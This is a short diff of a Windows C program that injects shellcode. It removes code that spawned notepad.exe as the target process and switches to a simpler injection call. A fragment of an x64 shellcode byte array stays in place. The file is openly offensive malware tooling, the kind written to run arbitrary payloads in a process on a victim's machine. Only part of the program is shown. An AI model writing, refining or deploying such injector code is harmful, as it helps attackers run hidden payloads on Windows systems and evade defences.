@@ -1,7 +1,5 @@
 #include "ShellcodeInjection.h"
 
-#define TARGET_PROCESS L"C:\\Windows\\System32\\notepad.exe"
-
 int main()
 {
 
@@ -17,21 +15,9 @@ int main()
 		  0x89, 0xe1, 0x48, 0x83, 0xec, 0x50, 0xff, 0xd7, 0x48, 0x83, 0xc4, 0x68, 0xc3 };
 
 	SIZE_T PayloadSize = sizeof(Shellcode);
-	HANDLE ProcessHandle = NULL;
-	HANDLE ThreadHandle = NULL;
-	DWORD ProcessId = 0;
-	DWORD ThreadId = 0;
 
-	if (!CreateTargetProcess(TARGET_PROCESS, &ProcessHandle, &ThreadHandle, &ProcessId, &ThreadId))
+	if (!ShellcodeInjection(Shellcode, PayloadSize))
 	{
-		WARN("Failed To Create a New Process: %ls", TARGET_PROCESS);
-		PRINT_ERROR("CreateTargetProcess");
-		return 1;
-	}
-
-	if (!ShellcodeInjection(ProcessHandle, ThreadHandle, Shellcode, PayloadSize, ProcessId, ThreadId))
-	{
-		WARN("Failed To Inject Target Process %ls w/ Payload!", TARGET_PROCESS);
 		PRINT_ERROR("ShellcodeInjection");
 		return 1;
 	}
